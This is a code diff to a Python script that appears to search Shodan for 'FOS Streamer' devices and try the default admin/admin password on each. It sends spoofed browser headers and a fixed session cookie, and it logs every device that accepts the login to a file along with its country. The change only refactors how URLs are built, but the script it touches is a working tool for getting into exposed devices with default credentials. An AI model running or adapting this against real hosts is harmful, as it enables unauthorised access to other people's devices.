@@ -15,7 +15,7 @@ import os
 import sys
 
 sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
-from common import get_api_key, open_output
+from common import get_api_key, http_url, open_output
 
 # Optionally hardcode your Shodan API key here, or leave empty to use $SHODAN_API_KEY
 API_KEY = ""
@@ -27,12 +27,12 @@ session = requests.Session()
 def login (IP,PORT,CC):
 	try:
 		paramsPost = {"password":"admin","submit":"Log in","username":"admin"}
-		headers = {"Accept":"text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8","Upgrade-Insecure-Requests":"1","User-Agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:54.0) Gecko/20100101 Firefox/54.0","Referer":"http://"+IP+":"+PORT+"/","Connection":"close","Accept-Language":"en-US,en;q=0.5","Content-Type":"application/x-www-form-urlencoded"}
+		headers = {"Accept":"text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8","Upgrade-Insecure-Requests":"1","User-Agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:54.0) Gecko/20100101 Firefox/54.0","Referer":http_url(IP, PORT)+"/","Connection":"close","Accept-Language":"en-US,en;q=0.5","Content-Type":"application/x-www-form-urlencoded"}
 		cookies = {"PHPSESSID":"sfkdjljkhsdfjhks"}
-		response = session.post("http://"+IP+":"+PORT+"/", data=paramsPost, headers=headers, cookies=cookies)
+		response = session.post(http_url(IP, PORT)+"/", data=paramsPost, headers=headers, cookies=cookies)
 		if response.status_code == 302:
 			print ("[*]Found Working FOS Streamer ... Logging to file.[*]")
-			login = "http://"+IP+":"+PORT+"/ -- Country: "+CC+""
+			login = http_url(IP, PORT)+"/ -- Country: "+CC+""
 			text_file = open("fos.txt", "a")
 			text_file.write(""+login+"\n")
 			text_file.close()
